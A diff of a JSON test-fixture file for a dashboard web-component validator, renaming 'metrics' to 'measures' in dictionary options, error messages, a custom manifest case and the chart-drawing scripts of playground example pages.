@@ -3,7 +3,7 @@
  "options": {
   "dictionary": {
    "dictionary": {
-    "metrics": [
+    "measures": [
      "revenue",
      "orders"
     ],
@@ -22,7 +22,7 @@
   "sandbox-dictionary": {
    "setup": "sandbox",
    "dictionary": {
-    "metrics": [
+    "measures": [
      "revenue",
      "orders"
     ],
@@ -62,7 +62,7 @@
   },
   "synonyms": {
    "dictionary": {
-    "metrics": [
+    "measures": [
      "revenue",
      "orders"
     ],
@@ -84,7 +84,7 @@
   },
   "many": {
    "dictionary": {
-    "metrics": [
+    "measures": [
      "measure_0",
      "measure_1",
      "measure_2",
@@ -200,7 +200,7 @@
   "playground": {
    "setup": "sandbox",
    "dictionary": {
-    "metrics": [
+    "measures": [
      "revenue",
      "net_revenue",
      "orders",
@@ -231,7 +231,7 @@
   "evals": {
    "setup": "sandbox",
    "dictionary": {
-    "metrics": [
+    "measures": [
      "revenue",
      "orders",
      "units",
@@ -799,7 +799,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "x-y",
-     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -820,7 +820,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "x-y",
-     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -841,7 +841,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "x-y",
-     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -862,7 +862,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "x-y",
-     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -914,7 +914,7 @@
      "code": "unknown-tag",
      "line": 7,
      "tag": "x-y",
-     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<x-y> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -1070,7 +1070,7 @@
    "html": "<bar-chart measure=\"nope\"></bar-chart>",
    "options": {
     "dictionary": {
-     "metrics": [
+     "measures": [
       "revenue"
      ]
     },
@@ -1186,7 +1186,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "gantt-view",
-     "message": "<gantt-view> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<gantt-view> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -2987,7 +2987,7 @@
   },
   {
    "name": "measure-option stands for measure",
-   "html": "<line-chart measure-option=\"metric\" time=\"month\"></line-chart><data-table by-option=\"axis\"></data-table><score-card measure-option=\"metric\"></score-card>",
+   "html": "<line-chart measure-option=\"kpi\" time=\"month\"></line-chart><data-table by-option=\"axis\"></data-table><score-card measure-option=\"kpi\"></score-card>",
    "errors": [
     {
      "code": "renamed",
@@ -3022,24 +3022,24 @@
   },
   {
    "name": "another manifest",
-   "html": "<my-chart></my-chart><my-chart metric-option=\"kpi\"></my-chart>",
+   "html": "<my-chart></my-chart><my-chart kpi-option=\"x\"></my-chart>",
    "options": {
     "manifest": {
      "tags": {
       "my-chart": {
        "kind": "chart",
        "attributes": {
-        "metric": {
+        "kpi": {
          "type": "measure"
         },
-        "metric-option": {
+        "kpi-option": {
          "type": "text"
         }
        },
        "requires": [
         [
-         "metric",
-         "metric-option"
+         "kpi",
+         "kpi-option"
         ]
        ]
       }
@@ -3051,8 +3051,8 @@
      "code": "missing-attribute",
      "line": 1,
      "tag": "my-chart",
-     "attribute": "metric",
-     "message": "<my-chart> needs one of these attributes: metric, metric-option."
+     "attribute": "kpi",
+     "message": "<my-chart> needs one of these attributes: kpi, kpi-option."
     }
    ],
    "warnings": []
@@ -3277,7 +3277,7 @@
    "html": "<bar-chart measure=\"profit\" by=\"store\"></bar-chart>",
    "options": {
     "dictionary": {
-     "metrics": [
+     "measures": [
       "profit"
      ]
     }
@@ -3305,7 +3305,7 @@
    "html": "<score-card measure=\"profit\"></score-card>",
    "options": {
     "dictionary": {
-     "metrics": [
+     "measures": [
       {
        "name": "revenue"
       },
@@ -4231,7 +4231,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "gantt-view",
-     "message": "<gantt-view> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<gantt-view> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -4244,7 +4244,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "my-widget",
-     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     },
     {
      "code": "unknown-attribute",
@@ -4271,7 +4271,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "my-widget",
-     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -4291,7 +4291,7 @@
      "code": "unknown-tag",
      "line": 1,
      "tag": "my-widget",
-     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <metrics-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
+     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <bi-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <tab-group>, <bi-markdown>, <bi-row>, <url-state>, <source-table>, <source-view>, <source-api>, <source-cube>, <source-supabase>, <bar-chart-grid>, <measures-explorer>, <tables-list>, <table-columns>, <output-email>, <output-teams>, <output-slack>, <output-google-chat>, <output-xlsx>, <output-png>."
     }
    ]
   },
@@ -4377,7 +4377,7 @@
   },
   {
    "name": "option-filter toggle",
-   "html": "<option-filter option=\"metric\" type=\"toggle\"></option-filter>",
+   "html": "<option-filter option=\"measure\" type=\"toggle\"></option-filter>",
    "errors": [],
    "warnings": []
   },
@@ -4957,7 +4957,7 @@
   },
   {
    "name": "playground: executive-report: Executive report",
-   "html": "<h1>Executive report</h1>\n<p>Retail sales, every channel. Updated daily.</p>\n<period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n<score-card measure=\"revenue\" compare=\"year\"></score-card>\n<score-card measure=\"orders\" compare=\"year\"></score-card>\n<score-card measure=\"avg_order_value\" compare=\"year\"></score-card>\n<score-card measure=\"discount_rate\" compare=\"year\"></score-card>\n<bi-row>\n  <tab-group>\n    <section>\n      <h2>Trend</h2>\n      <line-chart measure=\"revenue\" time=\"week\" compare=\"year\" title=\"Weekly revenue vs last year\" height=\"300px\"></line-chart>\n    </section>\n    <section>\n      <h2>Channels</h2>\n      <bar-chart measure=\"revenue\" by=\"channel\" sort-by=\"revenue\" title=\"Revenue\" height=\"260px\"></bar-chart>\n      <line-chart measure=\"discount_rate\" time=\"month\" breakdown-by=\"channel\" title=\"Discount rate\" height=\"260px\"></line-chart>\n    </section>\n    <section>\n      <h2>Countries</h2>\n      <data-table by=\"country\" measure=\"revenue,net_revenue,orders,avg_order_value,discount_rate\" sort-by=\"revenue\"></data-table>\n    </section>\n  </tab-group>\n  <section>\n    <h2>Share of revenue</h2>\n    <p><small>Click a country to filter the page.</small></p>\n    <ol id=\"ranking\"></ol>\n  </section>\n</bi-row>\n\n<details>\n  <summary>How these figures are computed</summary>\n  <p><strong>Revenue</strong> is before discounts; <strong>net revenue</strong> is after.</p>\n  <p><strong>Discount rate</strong> is the discounts granted divided by revenue.</p>\n  <p>Each change compares the period with the same days one year earlier.</p>\n</details>\n\n<script type=\"module\">\n  const { dashboard } = window;\n  const list = document.getElementById('ranking');\n\n  async function render() {\n    // Like the components: this list ignores its own filter, and dims what is not selected instead\n    const { country: selection, ...filters } = dashboard.filters.getAll();\n    const selected = [].concat(selection ?? []);\n    const { rows } = await dashboard.query({ metrics: ['revenue'], dimensions: ['country'], sort_by: 'revenue', filters });\n    const total = rows.reduce((sum, row) => sum + row.revenue, 0);\n    list.replaceChildren(...rows.map((row) => {\n      const share = total ? Math.round(100 * row.revenue / total) : 0;\n      const item = document.createElement('li');\n      const button = document.createElement('button');\n      button.type = 'button';\n      button.textContent = row.country + ': ' + share + '%';\n      button.setAttribute('aria-pressed', String(selected.includes(row.country)));\n      button.onclick = (event) => dashboard.filters.toggle('country', row.country, { multi: event.ctrlKey || event.metaKey });\n      const bar = document.createElement('progress');\n      bar.max = 100;\n      bar.value = share;\n      item.append(button, bar);\n      return item;\n    }));\n  }\n\n  dashboard.subscribe((change) => ['filters', 'dateRange', 'options', 'variables'].includes(change.type) && render());\n  render();\n</script>\n",
+   "html": "<h1>Executive report</h1>\n<p>Retail sales, every channel. Updated daily.</p>\n<period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n<score-card measure=\"revenue\" compare=\"year\"></score-card>\n<score-card measure=\"orders\" compare=\"year\"></score-card>\n<score-card measure=\"avg_order_value\" compare=\"year\"></score-card>\n<score-card measure=\"discount_rate\" compare=\"year\"></score-card>\n<bi-row>\n  <tab-group>\n    <section>\n      <h2>Trend</h2>\n      <line-chart measure=\"revenue\" time=\"week\" compare=\"year\" title=\"Weekly revenue vs last year\" height=\"300px\"></line-chart>\n    </section>\n    <section>\n      <h2>Channels</h2>\n      <bar-chart measure=\"revenue\" by=\"channel\" sort-by=\"revenue\" title=\"Revenue\" height=\"260px\"></bar-chart>\n      <line-chart measure=\"discount_rate\" time=\"month\" breakdown-by=\"channel\" title=\"Discount rate\" height=\"260px\"></line-chart>\n    </section>\n    <section>\n      <h2>Countries</h2>\n      <data-table by=\"country\" measure=\"revenue,net_revenue,orders,avg_order_value,discount_rate\" sort-by=\"revenue\"></data-table>\n    </section>\n  </tab-group>\n  <section>\n    <h2>Share of revenue</h2>\n    <p><small>Click a country to filter the page.</small></p>\n    <ol id=\"ranking\"></ol>\n  </section>\n</bi-row>\n\n<details>\n  <summary>How these figures are computed</summary>\n  <p><strong>Revenue</strong> is before discounts; <strong>net revenue</strong> is after.</p>\n  <p><strong>Discount rate</strong> is the discounts granted divided by revenue.</p>\n  <p>Each change compares the period with the same days one year earlier.</p>\n</details>\n\n<script type=\"module\">\n  const { dashboard } = window;\n  const list = document.getElementById('ranking');\n\n  async function render() {\n    // Like the components: this list ignores its own filter, and dims what is not selected instead\n    const { country: selection, ...filters } = dashboard.filters.getAll();\n    const selected = [].concat(selection ?? []);\n    const { rows } = await dashboard.query({ measures: ['revenue'], dimensions: ['country'], sort_by: 'revenue', filters });\n    const total = rows.reduce((sum, row) => sum + row.revenue, 0);\n    list.replaceChildren(...rows.map((row) => {\n      const share = total ? Math.round(100 * row.revenue / total) : 0;\n      const item = document.createElement('li');\n      const button = document.createElement('button');\n      button.type = 'button';\n      button.textContent = row.country + ': ' + share + '%';\n      button.setAttribute('aria-pressed', String(selected.includes(row.country)));\n      button.onclick = (event) => dashboard.filters.toggle('country', row.country, { multi: event.ctrlKey || event.metaKey });\n      const bar = document.createElement('progress');\n      bar.max = 100;\n      bar.value = share;\n      item.append(button, bar);\n      return item;\n    }));\n  }\n\n  dashboard.subscribe((change) => ['filters', 'dateRange', 'options', 'variables'].includes(change.type) && render());\n  render();\n</script>\n",
    "options": "playground",
    "errors": [],
    "warnings": []
@@ -4978,14 +4978,14 @@
   },
   {
    "name": "playground: category-mix: Category mix",
-   "html": "<h1>Category mix</h1>\n<period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n<value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n<section>\n  <h2>Revenue and average order value by category</h2>\n  <div id=\"mix\"></div>\n</section>\n\n<script type=\"module\">\n  const { dashboard, echarts } = window;\n  const element = document.getElementById('mix');\n  let chart;\n\n  async function render(change) {\n    if (!chart || change?.type === 'theme') {\n      chart?.dispose();\n      chart = echarts.init(element, 'app', { height: 320 });\n    }\n    const { rows, meta } = await dashboard.query({\n      metrics: ['revenue', 'avg_order_value'],\n      dimensions: ['category'],\n      sort_by: 'revenue',\n    });\n    chart.setOption({\n      tooltip: { trigger: 'axis' },\n      legend: { top: 0 },\n      grid: { containLabel: true, left: 12, right: 12, top: 40, bottom: 12 },\n      xAxis: { type: 'category', data: rows.map((row) => row.category) },\n      yAxis: [\n        { type: 'value', name: meta.labels.revenue },\n        { type: 'value', name: meta.labels.avg_order_value, splitLine: { show: false } },\n      ],\n      series: [\n        { name: meta.labels.revenue, type: 'bar', data: rows.map((row) => Math.round(row.revenue)) },\n        { name: meta.labels.avg_order_value, type: 'line', yAxisIndex: 1, data: rows.map((row) => Math.round(row.avg_order_value)) },\n      ],\n    }, true);\n  }\n\n  new ResizeObserver(() => chart?.resize()).observe(element);\n  dashboard.subscribe(render);\n  render();\n</script>\n",
+   "html": "<h1>Category mix</h1>\n<period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n<value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n<section>\n  <h2>Revenue and average order value by category</h2>\n  <div id=\"mix\"></div>\n</section>\n\n<script type=\"module\">\n  const { dashboard, echarts } = window;\n  const element = document.getElementById('mix');\n  let chart;\n\n  async function render(change) {\n    if (!chart || change?.type === 'theme') {\n      chart?.dispose();\n      chart = echarts.init(element, 'app', { height: 320 });\n    }\n    const { rows, meta } = await dashboard.query({\n      measures: ['revenue', 'avg_order_value'],\n      dimensions: ['category'],\n      sort_by: 'revenue',\n    });\n    chart.setOption({\n      tooltip: { trigger: 'axis' },\n      legend: { top: 0 },\n      grid: { containLabel: true, left: 12, right: 12, top: 40, bottom: 12 },\n      xAxis: { type: 'category', data: rows.map((row) => row.category) },\n      yAxis: [\n        { type: 'value', name: meta.labels.revenue },\n        { type: 'value', name: meta.labels.avg_order_value, splitLine: { show: false } },\n      ],\n      series: [\n        { name: meta.labels.revenue, type: 'bar', data: rows.map((row) => Math.round(row.revenue)) },\n        { name: meta.labels.avg_order_value, type: 'line', yAxisIndex: 1, data: rows.map((row) => Math.round(row.avg_order_value)) },\n      ],\n    }, true);\n  }\n\n  new ResizeObserver(() => chart?.resize()).observe(element);\n  dashboard.subscribe(render);\n  render();\n</script>\n",
    "options": "playground",
    "errors": [],
    "warnings": []
   },
   {
    "name": "playground: category-mix: Category mix",
-   "html": "<h1>Category mix</h1>\n<period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n<value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n<score-card measure=\"revenue\"></score-card>\n<score-card measure=\"avg_order_value\"></score-card>\n<score-card measure=\"units\"></score-card>\n<bi-row>\n  <section>\n    <h2>Revenue and average order value by category</h2>\n    <p><small>Click a bar to filter the page.</small></p>\n    <div id=\"mix\"></div>\n  </section>\n  <line-chart measure=\"revenue\" time=\"month\" title=\"Monthly revenue\" height=\"320px\"></line-chart>\n</bi-row>\n\n<script type=\"module\">\n  const { dashboard, echarts } = window;\n  const element = document.getElementById('mix');\n  let chart;\n\n  async function render(change) {\n    if (!chart || change?.type === 'theme') {\n      chart?.dispose();\n      chart = echarts.init(element, 'app', { height: 320 });\n      // A click on a bar filters the rest of the page (Ctrl / Cmd + click selects several)\n      chart.on('click', (params) => {\n        const event = params.event.event;\n        dashboard.filters.toggle('category', params.name, { multi: event.ctrlKey || event.metaKey });\n      });\n    }\n    // Like the components: this chart ignores its own filter, and highlights the selection instead\n    const { category: selection, ...filters } = dashboard.filters.getAll();\n    const selected = [].concat(selection ?? []);\n    const { rows, meta } = await dashboard.query({\n      metrics: ['revenue', 'avg_order_value'],\n      dimensions: ['category'],\n      sort_by: 'revenue',\n      filters,\n    });\n    chart.setOption({\n      tooltip: { trigger: 'axis' },\n      legend: { top: 0 },\n      grid: { containLabel: true, left: 12, right: 12, top: 40, bottom: 12 },\n      xAxis: { type: 'category', data: rows.map((row) => row.category) },\n      yAxis: [\n        { type: 'value', name: meta.labels.revenue },\n        { type: 'value', name: meta.labels.avg_order_value, splitLine: { show: false } },\n      ],\n      series: [\n        {\n          name: meta.labels.revenue,\n          type: 'bar',\n          data: rows.map((row) => ({\n            value: Math.round(row.revenue),\n            itemStyle: { opacity: selected.length && !selected.includes(row.category) ? 0.3 : 1 },\n          })),\n        },\n        { name: meta.labels.avg_order_value, type: 'line', yAxisIndex: 1, data: rows.map((row) => Math.round(row.avg_order_value)) },\n      ],\n    }, true);\n  }\n\n  new ResizeObserver(() => chart?.resize()).observe(element);\n  dashboard.subscribe(render);\n  render();\n</script>\n",
+   "html": "<h1>Category mix</h1>\n<period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n<value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n<score-card measure=\"revenue\"></score-card>\n<score-card measure=\"avg_order_value\"></score-card>\n<score-card measure=\"units\"></score-card>\n<bi-row>\n  <section>\n    <h2>Revenue and average order value by category</h2>\n    <p><small>Click a bar to filter the page.</small></p>\n    <div id=\"mix\"></div>\n  </section>\n  <line-chart measure=\"revenue\" time=\"month\" title=\"Monthly revenue\" height=\"320px\"></line-chart>\n</bi-row>\n\n<script type=\"module\">\n  const { dashboard, echarts } = window;\n  const element = document.getElementById('mix');\n  let chart;\n\n  async function render(change) {\n    if (!chart || change?.type === 'theme') {\n      chart?.dispose();\n      chart = echarts.init(element, 'app', { height: 320 });\n      // A click on a bar filters the rest of the page (Ctrl / Cmd + click selects several)\n      chart.on('click', (params) => {\n        const event = params.event.event;\n        dashboard.filters.toggle('category', params.name, { multi: event.ctrlKey || event.metaKey });\n      });\n    }\n    // Like the components: this chart ignores its own filter, and highlights the selection instead\n    const { category: selection, ...filters } = dashboard.filters.getAll();\n    const selected = [].concat(selection ?? []);\n    const { rows, meta } = await dashboard.query({\n      measures: ['revenue', 'avg_order_value'],\n      dimensions: ['category'],\n      sort_by: 'revenue',\n      filters,\n    });\n    chart.setOption({\n      tooltip: { trigger: 'axis' },\n      legend: { top: 0 },\n      grid: { containLabel: true, left: 12, right: 12, top: 40, bottom: 12 },\n      xAxis: { type: 'category', data: rows.map((row) => row.category) },\n      yAxis: [\n        { type: 'value', name: meta.labels.revenue },\n        { type: 'value', name: meta.labels.avg_order_value, splitLine: { show: false } },\n      ],\n      series: [\n        {\n          name: meta.labels.revenue,\n          type: 'bar',\n          data: rows.map((row) => ({\n            value: Math.round(row.revenue),\n            itemStyle: { opacity: selected.length && !selected.includes(row.category) ? 0.3 : 1 },\n          })),\n        },\n        { name: meta.labels.avg_order_value, type: 'line', yAxisIndex: 1, data: rows.map((row) => Math.round(row.avg_order_value)) },\n      ],\n    }, true);\n  }\n\n  new ResizeObserver(() => chart?.resize()).observe(element);\n  dashboard.subscribe(render);\n  render();\n</script>\n",
    "options": "playground",
    "errors": [],
    "warnings": []
@@ -5021,7 +5021,7 @@
   },
   {
    "name": "playground: stress-test: Sandbox stress test",
